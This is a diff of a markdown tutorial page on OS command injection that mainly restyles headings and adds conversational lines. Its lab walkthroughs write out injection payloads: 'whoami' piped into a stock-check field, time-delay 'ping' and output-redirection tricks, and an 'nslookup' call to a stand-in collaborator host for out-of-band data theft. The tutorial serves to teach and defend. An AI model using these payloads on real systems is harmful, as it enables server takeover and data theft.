@@ -6,7 +6,7 @@
 
 You ask the website to check the stock. Behind the scenes it types a command on its own computer. So what if you add a second command to your question? The computer just does as it's told.
 
-**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation](#mitigation)
+**On this page:** [So, what is it?](#so-what-is-it) · [Impact: why should you care?](#impact-why-should-you-care) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
 
 <details>
 <summary><b>Jump to a lab (5)</b></summary>
@@ -19,11 +19,13 @@ You ask the website to check the stock. Behind the scenes it types a command on 
 
 </details>
 
-## What it is
+## So, what is it?
 
 The app passes user input to the operating system without proper checks. An attacker can then run commands and may take over the application and its data.
 
-## Impact
+## Impact: why should you care?
+
+This one is as bad as it sounds:
 
 - The attacker runs commands on the server.
 - All application data can be read or changed.
@@ -32,13 +34,15 @@ The app passes user input to the operating system without proper checks. An atta
 
 ## Labs
 
+We start by asking the server a simple question: who are you?
+
 ### Lab: Simple command injection
 
-**Goal:** Find out which user the server runs as.
+**Your goal:** Find out which user the server runs as.
 
-**Method:** The `|` symbol passes control to a second command.
+**The method:** The `|` symbol passes control to a second command.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Open a product, click **Check stock** and send the request to Repeater.
 2. Find `storeId` and change it to:
@@ -51,11 +55,11 @@ storeId=1|whoami
 
 ### Lab: Blind injection with a time delay
 
-**Goal:** Prove that a command ran when nothing is shown.
+**Your goal:** Prove that a command ran when nothing is shown.
 
-**Method:** `ping` with a count takes a known time. A slow reply is your proof.
+**The method:** `ping` with a count takes a known time. A slow reply is your proof.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Send the **Submit feedback** request to Repeater.
 2. Test each field: name, email, subject and message. Here, `email` is the weak one.
@@ -69,11 +73,11 @@ email=x||ping+-c+10+127.0.0.1||
 
 ### Lab: Blind injection with output redirection
 
-**Goal:** Read the result of `whoami`.
+**Your goal:** Read the result of `whoami`.
 
-**Method:** Save the output in a folder that the website serves, then open the file.
+**The method:** Save the output in a folder that the website serves, then open the file.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Change `email` in the feedback request:
 
@@ -92,11 +96,11 @@ GET /image?filename=output.txt
 
 ### Lab: Blind injection with an external server
 
-**Goal:** Make the server contact you.
+**Your goal:** Make the server contact you.
 
-**Method:** `nslookup` asks for your domain name, and Collaborator records it.
+**The method:** `nslookup` asks for your domain name, and Collaborator records it.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Change `email`:
 
@@ -108,11 +112,11 @@ email=x||nslookup+x.YOUR-COLLABORATOR||
 
 ### Lab: Blind injection with data theft
 
-**Goal:** Receive the output of a command.
+**Your goal:** Receive the output of a command.
 
-**Method:** Backticks run a command first and place its result in the domain name.
+**The method:** Backticks run a command first and place its result in the domain name.
 
-**Steps**
+**Let's do it, step by step**
 
 1. Change `email`:
 
@@ -137,7 +141,9 @@ On Unix, a command can also run inside another one:
 $(command)
 ```
 
-## Mitigation
+## Mitigation: how do we fix it?
+
+The best fix is to never give the input a chance:
 
 The best fix is not to call operating system commands from application code. If you have to:
 
@@ -146,5 +152,9 @@ The best fix is not to call operating system commands from application code. If 
 - Allow only letters and digits, with no spaces or symbols.
 
 ---
+
+### Before you go
+
+From a stock check to a command line. Quite a trip! Next, a letter with a hidden errand inside.
 
 Previous: [NoSQL injection](10-nosql-injection.md) | Next: [XML injection and XXE](12-xml-injection-xxe.md)
